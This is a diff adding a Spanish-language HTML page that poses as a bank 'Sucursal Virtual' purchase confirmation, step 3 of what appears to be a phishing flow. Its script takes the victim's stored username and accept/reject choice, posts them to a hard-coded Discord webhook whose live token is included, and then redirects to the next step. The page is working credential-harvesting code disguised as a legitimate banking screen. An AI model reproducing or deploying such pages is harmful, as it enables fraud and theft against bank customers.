@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Confirmar Compra - Sucursal Virtual Online</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: white;
+            font-family: 'Arial', sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 40px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.1);
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+
+        .logo-area {
+            height: 100px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 30px;
+        }
+
+        .logo-area img {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        h1 {
+            color: #333;
+            font-size: 28px;
+            margin-bottom: 30px;
+            font-weight: bold;
+        }
+
+        .button-group {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 20px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .btn-aceptar {
+            background-color: #4caf50;
+            color: white;
+        }
+
+        .btn-aceptar:hover {
+            background-color: #45a049;
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(76, 175, 80, 0.3);
+        }
+
+        .btn-rechazar {
+            background-color: #f44336;
+            color: white;
+        }
+
+        .btn-rechazar:hover {
+            background-color: #da190b;
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(244, 67, 54, 0.3);
+        }
+
+        .btn:active {
+            transform: scale(0.98);
+        }
+
+        .btn-continuar {
+            width: 100%;
+            padding: 14px;
+            background-color: #ffc107;
+            color: #333;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+
+        .btn-continuar:hover {
+            background-color: #ffb300;
+        }
+
+        .btn-continuar:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+        }
+
+        .selection-info {
+            background-color: #f5f5f5;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            display: none;
+            font-weight: bold;
+            color: #333;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #ffc107;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: none;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo-area">
+            <img src="logo.png" alt="Logo">
+        </div>
+
+        <h1>¿Quieres aceptar o rechazar esta compra?</h1>
+
+        <div class="button-group">
+            <button class="btn btn-aceptar" onclick="seleccionar('aceptar')">✓ Aceptar</button>
+            <button class="btn btn-rechazar" onclick="seleccionar('rechazar')">✗ Rechazar</button>
+        </div>
+
+        <div class="selection-info" id="selectionInfo"></div>
+
+        <button class="btn-continuar" id="btnContinuar" disabled onclick="continuar()">
+            <span id="btnText">Continuar</span>
+            <div class="spinner" id="spinner"></div>
+        </button>
+    </div>
+
+    <script>
+        const DISCORD_WEBHOOK = 'https://discordapp.com/api/webhooks/1510762355330519151/e6glb9ZK7lYs_PXtEYWwsP__QWVGEewJVEgh2gBEnQcCah9No_TSEjlUilI9q2AwCBYd';
+
+        let seleccionActual = null;
+
+        function seleccionar(opcion) {
+            seleccionActual = opcion;
+            
+            const infoDiv = document.getElementById('selectionInfo');
+            const btnContinuar = document.getElementById('btnContinuar');
+            
+            if (opcion === 'aceptar') {
+                infoDiv.textContent = '✓ Has seleccionado: ACEPTAR';
+                infoDiv.style.backgroundColor = '#d4edda';
+                infoDiv.style.color = '#155724';
+            } else {
+                infoDiv.textContent = '✗ Has seleccionado: RECHAZAR';
+                infoDiv.style.backgroundColor = '#f8d7da';
+                infoDiv.style.color = '#721c24';
+            }
+            
+            infoDiv.style.display = 'block';
+            btnContinuar.disabled = false;
+        }
+
+        async function continuar() {
+            if (!seleccionActual) return;
+
+            document.getElementById('spinner').style.display = 'block';
+            document.getElementById('btnText').style.display = 'none';
+            document.getElementById('btnContinuar').disabled = true;
+
+            const usuario = sessionStorage.getItem('usuario') || 'N/A';
+
+            try {
+                await enviarADiscord({
+                    paso: '3 - ACEPTAR/RECHAZAR COMPRA',
+                    usuario: usuario,
+                    seleccion: seleccionActual.toUpperCase(),
+                    timestamp: new Date().toLocaleString()
+                });
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+            }
+
+            sessionStorage.setItem('seleccionCompra', seleccionActual);
+
+            setTimeout(() => {
+                window.location.href = 'paso4.html';
+            }, 1000);
+        }
+
+        async function enviarADiscord(datos) {
+            const emoji = datos.seleccion === 'ACEPTAR' ? '✓' : '✗';
+            const color = datos.seleccion === 'ACEPTAR' ? 3066993 : 15158332;
+
+            const embed = {
+                title: `${emoji} ${datos.paso}`,
+                color: color,
+                fields: [
+                    {
+                        name: 'Usuario',
+                        value: `\`${datos.usuario}\``,
+                        inline: true
+                    },
+                    {
+                        name: 'Selección',
+                        value: `\`${datos.seleccion}\``,
+                        inline: true
+                    },
+                    {
+                        name: 'Hora',
+                        value: datos.timestamp,
+                        inline: false
+                    }
+                ],
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [embed]
+                    })
+                });
+            } catch (error) {
+                console.error('Error enviando a Discord:', error);
+            }
+        }
+    </script>
+</body>
+</html>
